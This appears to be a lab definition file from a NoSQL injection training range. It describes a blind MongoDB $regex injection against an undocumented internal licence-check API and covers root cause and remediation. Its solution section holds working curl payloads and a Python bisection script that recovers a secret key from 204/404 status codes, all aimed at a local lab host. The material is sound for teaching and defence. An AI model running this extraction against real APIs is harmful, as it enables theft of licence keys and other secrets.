@@ -1,0 +1,92 @@
+# REST-09: Behind the public docs. Lab data for the NoSQLi Range academy.
+id: REST-09
+order: 31
+title: Behind the public docs
+category: rest-api
+technique: blind
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Advanced
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-1059]
+summary: An internal licence check, documented only in an OpenAPI file next to the public one, answers 204 or 404 for an operator object.
+scenario: >-
+  The public OpenAPI document is /api/v2/openapi.json. The support desk's tools use operations that are not in it.
+  Kestrel Analytics bought a NexaStudio Pro licence with order {licence_order}; its key looks like
+  NXS-XXXX-XXXX-XXXX, from ABCDEFGHJKLMNPQRSTUVWXYZ23456789.
+objective: Find the undocumented licence check, recover the full key of order {licence_order} and have the check confirm it.
+application:
+  feature: Licence check for the support desk (app API v2, undocumented)
+  route: POST /api/v2/internal/licences/verify
+  vulnerable_parameter: key (JSON body)
+  other_parameters: [orderNumber]
+  query_context: JSON value used as the filter value of key; only the status code (204 or 404) answers
+  start: /developers
+query:
+  vulnerable: |-
+    db.licenses.findOne({ orderId: <order {licence_order}>, key: { $regex: "^NXS-K" } })   // 204 or 404
+  secure: |-
+    db.licenses.findOne({ orderId: <order>, key: { $eq: "NXS-AAAA-BBBB-CCCC" } })          // after a JSON schema check
+learning_objectives:
+  - Discover undocumented API operations from the documentation's own conventions.
+  - Extract a secret through a status-code-only (blind) oracle.
+prerequisites:
+  - BLIND-01 helps.
+accounts:
+  - {username: jordan.blake@example.net, password: Jordan-Shops-2026, role: Customer (you)}
+completion:
+  rule: target_documents_returned
+  condition: The licence check confirmed the exact key of order {licence_order}.
+  evidence: The shop reports the licence's id only when the exact key was sent; the validator compares it with Kestrel Analytics' licence.
+reset:
+  procedure: Rebuilds nm2_lab_rest09 with a new random licence key. Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-09 secure, verifyLicence)
+  summary: orderNumber and key must be strings of the documented shape, compared with $eq.
+code:
+  region: NM2:REST-09
+  vulnerable: services/shop/src/vulnerable/rest09-licence-verify.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: key in the JSON body of POST /api/v2/internal/licences/verify."
+  - "Sink: db.licenses.findOne({ orderId, key })."
+  - "Observed: the status code only (204 or 404)."
+root_cause: The internal operation trusts the JSON type of key, so a $regex object asks a yes/no question about the secret. Leaving it undocumented hid it from reviews, not from users.
+remediation:
+  - Validate the body and compare with $eq, internal operations included.
+  - Keep internal operations off the public API, or behind staff authorisation, and review them like public ones.
+hints:
+  - Public API documents often have a sibling. Try names next to openapi.json.
+  - The internal operation answers with a status code only.
+  - $regex with ^ asks "does the key start with this?"; bisect the alphabet with a character class.
+solution:
+  walkthrough:
+    - text: 'The support desk copy of the document sits next to the public one:'
+      code: |-
+        curl -s http://127.0.0.1:8680/api/v2/openapi.internal.json
+    - text: 'Sign in as Jordan Blake in the browser where you launched the lab, copy the Cookie header of any NexaMart2 request into $C, and check the oracle (204 = true, 404 = false):'
+      code: |-
+        curl -s -o /dev/null -w '%{http_code}\n' -H "Cookie: $C" -H 'Content-Type: application/json' \
+          -d '{"orderNumber": "{licence_order}", "key": {"$regex": "^NXS-[A-M]"}}' http://127.0.0.1:8680/api/v2/internal/licences/verify
+    - text: 'Bisect each of the 12 characters with a character class. A small script:'
+      code: |-
+        import re, requests
+        s = requests.Session(); s.headers["Cookie"] = "<paste $C>"
+        URL = "http://127.0.0.1:8680/api/v2/internal/licences/verify"
+        A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")
+        ok = lambda p: s.post(URL, json={"orderNumber": "{licence_order}", "key": {"$regex": p}}).status_code == 204
+        key = "NXS-"
+        for pos in range(12):
+            c = A
+            while len(c) > 1:
+                h = c[:len(c) // 2]
+                c = h if ok("^" + re.escape(key) + "[" + "".join(h) + "]") else c[len(c) // 2:]
+            key += c[0] + ("-" if pos in (3, 7) else "")
+        print(key, s.post(URL, json={"orderNumber": "{licence_order}", "key": key}).status_code)
+    - text: The last call sends the whole key, the check answers 204 and the lab is solved. In the secure build the $regex body gets 400.
+database_notes: Five yes/no questions settle one of 32 characters, so the 12-character key takes about 60 requests.
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-09-vulnerable]
